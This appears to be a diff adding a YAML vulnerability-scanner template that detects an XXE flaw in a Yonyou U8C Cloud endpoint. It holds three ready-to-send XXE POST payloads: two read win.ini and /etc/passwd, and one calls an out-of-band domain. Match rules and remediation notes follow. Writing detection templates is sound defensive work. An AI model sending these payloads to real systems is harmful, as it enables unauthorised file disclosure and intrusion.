@@ -1,0 +1,112 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-2363
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: POST
+    Url: /hrss/dorado/smartweb2.showRPCLoadingTip.d?skin=default&__rpc=true&windows=1
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: __type=updateData&__viewInstanceId=nc.bs.hrss.rm.ResetPassword~nc.bs.hrss.rm.ResetPasswordViewModel&__xml=<!DOCTYPE z [<!ENTITY test  SYSTEM "file:///c:/windows/win.ini" >]><rpc transaction="10" method="resetPwd"><def><dataset type="Custom" id="dsResetPwd"><f name="user"></f></dataset></def><data><rs dataset="dsResetPwd"><r id="10008" state="insert"><n><v>1</v></n></r></rs></data><vps><p name="__profileKeys">%26test;</p></vps></rpc>
+    AdditionalParams: ""
+    Remark: 第1步：来源 POC 原始请求（匹配语义原样保留）
+    ExecuteCondition: ""
+  - Method: POST
+    Url: /hrss/dorado/smartweb2.showRPCLoadingTip.d?skin=default&__rpc=true&linux=1
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: __type=updateData&__viewInstanceId=nc.bs.hrss.rm.ResetPassword~nc.bs.hrss.rm.ResetPasswordViewModel&__xml=<!DOCTYPE z [<!ENTITY test  SYSTEM "file:///etc/passwd" >]><rpc transaction="10" method="resetPwd"><def><dataset type="Custom" id="dsResetPwd"><f name="user"></f></dataset></def><data><rs dataset="dsResetPwd"><r id="10008" state="insert"><n><v>1</v></n></r></rs></data><vps><p name="__profileKeys">%26test;</p></vps></rpc>
+    AdditionalParams: ""
+    Remark: 第2步：来源 POC 原始请求（匹配语义原样保留）
+    ExecuteCondition: ""
+  - Method: POST
+    Url: /hrss/dorado/smartweb2.showRPCLoadingTip.d?skin=default&__rpc=true&out=1
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: __type=updateData&__viewInstanceId=nc.bs.hrss.rm.ResetPassword~nc.bs.hrss.rm.ResetPasswordViewModel&__xml=<!DOCTYPE z [<!ENTITY test  SYSTEM "http://$oobDomain" >]><rpc transaction="10" method="resetPwd"><def><dataset type="Custom" id="dsResetPwd"><f name="user"></f></dataset></def><data><rs dataset="dsResetPwd"><r id="10008" state="insert"><n><v>1</v></n></r></rs></data><vps><p name="__profileKeys">%26test;</p></vps></rpc>
+    AdditionalParams: ""
+    Remark: 第3步：来源 POC 原始请求（匹配语义原样保留）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: status
+    ResponseIndex: -1
+    Target: status
+    Condition: equals
+    Content: "200"
+    Logic: ""
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_all
+    Content: '[fonts]","__profileKeys'
+    Logic: and
+    SpecialRules: []
+  - MatchType: status
+    ResponseIndex: -1
+    Target: status
+    Condition: equals
+    Content: "200"
+    Logic: ""
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_all
+    Content: root:","__profileKeys
+    Logic: and
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: 2
+    Target: body
+    Condition: contains
+    Content: dns
+    Logic: and
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-200
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - java
+Tech:
+  - yonyou
+Tags:
+  - xxe
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: 用友-U8C-Cloud-smartweb2-showrpcloadingtip-XXE
+    Description: |-
+      判定依据：状态码 200；响应体包含 [fonts]","__profileKeys；状态码 200；响应体包含 root:","__profileKeys（沿用来源 POC 的匹配语义）。
+      特征随目标版本/部署变化时可能漏报；命中后建议人工复核确认。
+    Solution: 升级到官方修复版本；对相关接口增加鉴权与参数校验；命中后按漏洞类型处置。
+    AffectedProducts: yongyou-u8c-showRPCLoadingTip-xxe
+  en:
+    Name: yongyou-u8c-showRPCLoadingTip-xxe
+    Description: |-
+      Judged with the source POC match semantics: status == 200 and response contains "[fonts]","__profileKeys" and status == 200 and response contains "root:","__profileKeys".
+      Misses when the response signature changes by version; review after a hit.
+    Solution: Upgrade to the official fixed version; add authentication and parameter validation; remediate by vulnerability type after a hit.
+    AffectedProducts: yongyou-u8c-showRPCLoadi
+PocType: yaml
+AddTime: 2026-10-02T00:00:00+08:00
+References: https://www.cnvd.org.cn/
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 3
+SearchText: ""
+Hash: ""
+Vip: 0
